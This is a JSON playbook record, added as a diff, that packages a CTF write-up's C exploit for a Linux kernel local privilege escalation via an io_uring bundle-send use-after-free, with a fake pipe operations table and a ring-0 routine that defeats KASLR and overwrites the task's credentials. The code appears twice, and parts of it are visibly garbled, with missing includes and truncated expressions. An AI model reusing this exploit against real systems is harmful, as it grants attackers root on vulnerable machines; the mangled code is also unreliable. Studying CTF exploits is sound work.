@@ -1,0 +1,151 @@
+{
+  "id": "silentzer0-blackhat-mea-quals-2026-writeups-e1a37b6fd6f0",
+  "technique_id": "TECH-A2940B64542EA265",
+  "name": "rexp",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "mitigations",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "bug-where LPE - nolibc build for delivery over the challenge's shell.\n * See pwn.c for the full write-up of the bug.",
+  "concept": "bug-where LPE - nolibc build for delivery over the challenge's shell.\n * See pwn.c for the full write-up of the bug.",
+  "objective": "Use the documented rexp script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "rexp",
+    "binary_exploitation"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "silentzer0/BlackHat-MEA-Quals-2026-Writeups",
+    "url": "https://github.com/silentzer0/BlackHat-MEA-Quals-2026-Writeups/blob/5d4a24c41fa92d292ebdf54de5c030b1b0e54f78/pwn/bug-where/solution/rexp.c",
+    "author": "silentzer0",
+    "license": "not stated",
+    "path": "pwn/bug-where/solution/rexp.c",
+    "commit": "5d4a24c41fa92d292ebdf54de5c030b1b0e54f78",
+    "retrieved_at": "2026-11-26T18:02:39.733624+00:00",
+    "content_sha256": "4c108834acce7432a7637c409214c4cf1b3f4723cf7e759dfd3f9a5b58e936db",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "52cb7d2a440cebf413ef79a18656ff5a85fd3104d325543eabcd63aa77513549",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 0,
+      "passed": 0,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/silentzer0/BlackHat-MEA-Quals-2026-Writeups/blob/5d4a24c41fa92d292ebdf54de5c030b1b0e54f78/pwn/bug-where/solution/rexp.c"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/silentzer0/BlackHat-MEA-Quals-2026-Writeups/blob/5d4a24c41fa92d292ebdf54de5c030b1b0e54f78/pwn/bug-where/solution/rexp.c"
+  ],
+  "source_repository": "silentzer0/BlackHat-MEA-Quals-2026-Writeups",
+  "author": "silentzer0",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T18:02:39.733684+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "rexp",
+      "binary_exploitation"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "bug-where LPE - nolibc build for delivery over the challenge's shell.\n * See pwn.c for the full write-up of the bug.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "rexp",
+      "phase": "exploitation",
+      "title": "rexp",
+      "action": "Run the documented rexp script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "/* bug-where LPE - nolibc build for delivery over the challenge's shell.\n * See pwn.c for the full write-up of the bug. */\n#include \n\n#ifndef IORING_RECVSEND_BUNDLE\n#define IORING_RECVSEND_BUNDLE (1U release call */\n#define TASK_CRED 0x7c8\t\t\t/* commit_creds: mov [r12+0x7c8],rbx */\n\nstatic long sys3(long n, long a, long b, long c)\n{ return __nolibc_syscall3(n, a, b, c); }\nstatic long sys6(long n, long a, long b, long c, long d, long e, long f)\n{ return __nolibc_syscall6(n, a, b, c, d, e, f); }\n\nstatic unsigned *sq_tail, *sq_mask, *sq_array, *cq_head, *cq_tail, *cq_mask;\nstatic struct io_uring_sqe *sqes;\nstatic struct io_uring_cqe *cqes;\nstatic int ring_fd, sfd;\nstatic struct io_uring_buf_ring *br;\nstatic unsigned pub_tail;\nstatic char *bufmem;\nstatic volatile int pwned;\nstatic unsigned long fake_ops[4];\n\n/*\n * Runs in ring 0 as pipe_buf_operations->release(), reached from\n * free_pipe_info() via its retpoline'd ops->release call.  The kernel reaches\n * percpu data as %gs:, so the KASLR slide is\n * needed - and our own return address hands it over: free_pipe_info's\n * indirect call sits at ffffffff8151aa68, so we come back to ...aa6d.\n */\nstatic void __attribute__((noinline)) kpwn(void *p, void *b)\n{\n\tunsigned long ra = (unsigned long) __builtin_return_address(0);\n\tunsigned long slide, ct, task;\n\tunsigned int *cred;\n\tint i;\n\n\t(void)p; (void)b;\n\tslide = (ra & ~0x1fffffUL) - (RA_FREE_PIPE_INFO & ~0x1fffffUL);\n\tct = CURRENT_TASK + slide;\n\tasm volatile (\"movq %%gs:(%1), %0\" : \"=r\" (task) : \"r\" (ct));\n\tif ((task >> 48) != 0xffff)\n\t\treturn;\n\tcred = *(unsigned int **)(task + TASK_CRED);\n\tif (((unsigned long) cred >> 48) != 0xffff)\n\t\treturn;\n\tfor (i = 2; i bufs[(pub_tail + i) & mask];\n\t\tb->addr = a[i]; b->len = l[i]; b->bid = i;\n\t}\n\tpub_tail += n;\n\t__atomic_store_n(&br->tail, pub_tail, __ATOMIC_RELEASE);\n}\n\nstatic int snd(void)\n{\n\tunsigned tail = *sq_tail, idx = tail & *sq_mask;\n\tstruct io_uring_sqe *s = &sqes[idx];\n\tunsigned head;\n\n\tmemset(s, 0, sizeof(*s));\n\ts->opcode = IORING_OP_SEND; s->fd = sfd; s->len = 0;\n\ts->flags = IOSQE_BUFFER_SELECT; s->buf_group = BGID;\n\ts->ioprio = IORING_RECVSEND_BUNDLE; s->msg_flags = MSG_DONTWAIT;\n\tsq_array[idx] = idx;\n\t__atomic_store_n(sq_tail, tail + 1, __ATOMIC_RELEASE);\n\n\tif (sys6(__NR_io_uring_enter, ring_fd, 1, 1, IORING_ENTER_GETEVENTS, 0, 0)  4, then 4 -> 64, and the buggy\n * tail kfree() drops the new array while kmsg->vec.iovec keeps pointing at it. */\nstatic void arm(unsigned long *addr, unsigned *len)\n{\n\tint i;\n\n\tfor (i = 0; i  0) { buf[n] = 0; printf(\"FLAG>>>%s<<<\\n\", buf); }\n\t\treturn 0;\n\t}\n\tprintf(\"[-] miss (partition)\\n\");\n\treturn 1;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "bug-where LPE - nolibc build for delivery over the challenge's shell.\n * See pwn.c for the full write-up of the bug.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "rexp",
+      "phase": "exploitation",
+      "title": "rexp",
+      "action": "Run the documented rexp script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "/* bug-where LPE - nolibc build for delivery over the challenge's shell.\n * See pwn.c for the full write-up of the bug. */\n#include \n\n#ifndef IORING_RECVSEND_BUNDLE\n#define IORING_RECVSEND_BUNDLE (1U release call */\n#define TASK_CRED 0x7c8\t\t\t/* commit_creds: mov [r12+0x7c8],rbx */\n\nstatic long sys3(long n, long a, long b, long c)\n{ return __nolibc_syscall3(n, a, b, c); }\nstatic long sys6(long n, long a, long b, long c, long d, long e, long f)\n{ return __nolibc_syscall6(n, a, b, c, d, e, f); }\n\nstatic unsigned *sq_tail, *sq_mask, *sq_array, *cq_head, *cq_tail, *cq_mask;\nstatic struct io_uring_sqe *sqes;\nstatic struct io_uring_cqe *cqes;\nstatic int ring_fd, sfd;\nstatic struct io_uring_buf_ring *br;\nstatic unsigned pub_tail;\nstatic char *bufmem;\nstatic volatile int pwned;\nstatic unsigned long fake_ops[4];\n\n/*\n * Runs in ring 0 as pipe_buf_operations->release(), reached from\n * free_pipe_info() via its retpoline'd ops->release call.  The kernel reaches\n * percpu data as %gs:, so the KASLR slide is\n * needed - and our own return address hands it over: free_pipe_info's\n * indirect call sits at ffffffff8151aa68, so we come back to ...aa6d.\n */\nstatic void __attribute__((noinline)) kpwn(void *p, void *b)\n{\n\tunsigned long ra = (unsigned long) __builtin_return_address(0);\n\tunsigned long slide, ct, task;\n\tunsigned int *cred;\n\tint i;\n\n\t(void)p; (void)b;\n\tslide = (ra & ~0x1fffffUL) - (RA_FREE_PIPE_INFO & ~0x1fffffUL);\n\tct = CURRENT_TASK + slide;\n\tasm volatile (\"movq %%gs:(%1), %0\" : \"=r\" (task) : \"r\" (ct));\n\tif ((task >> 48) != 0xffff)\n\t\treturn;\n\tcred = *(unsigned int **)(task + TASK_CRED);\n\tif (((unsigned long) cred >> 48) != 0xffff)\n\t\treturn;\n\tfor (i = 2; i bufs[(pub_tail + i) & mask];\n\t\tb->addr = a[i]; b->len = l[i]; b->bid = i;\n\t}\n\tpub_tail += n;\n\t__atomic_store_n(&br->tail, pub_tail, __ATOMIC_RELEASE);\n}\n\nstatic int snd(void)\n{\n\tunsigned tail = *sq_tail, idx = tail & *sq_mask;\n\tstruct io_uring_sqe *s = &sqes[idx];\n\tunsigned head;\n\n\tmemset(s, 0, sizeof(*s));\n\ts->opcode = IORING_OP_SEND; s->fd = sfd; s->len = 0;\n\ts->flags = IOSQE_BUFFER_SELECT; s->buf_group = BGID;\n\ts->ioprio = IORING_RECVSEND_BUNDLE; s->msg_flags = MSG_DONTWAIT;\n\tsq_array[idx] = idx;\n\t__atomic_store_n(sq_tail, tail + 1, __ATOMIC_RELEASE);\n\n\tif (sys6(__NR_io_uring_enter, ring_fd, 1, 1, IORING_ENTER_GETEVENTS, 0, 0)  4, then 4 -> 64, and the buggy\n * tail kfree() drops the new array while kmsg->vec.iovec keeps pointing at it. */\nstatic void arm(unsigned long *addr, unsigned *len)\n{\n\tint i;\n\n\tfor (i = 0; i  0) { buf[n] = 0; printf(\"FLAG>>>%s<<<\\n\", buf); }\n\t\treturn 0;\n\t}\n\tprintf(\"[-] miss (partition)\\n\");\n\treturn 1;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T18:02:40.507154+00:00",
+  "updated_at": "2026-11-26T18:02:40.507172+00:00"
+}
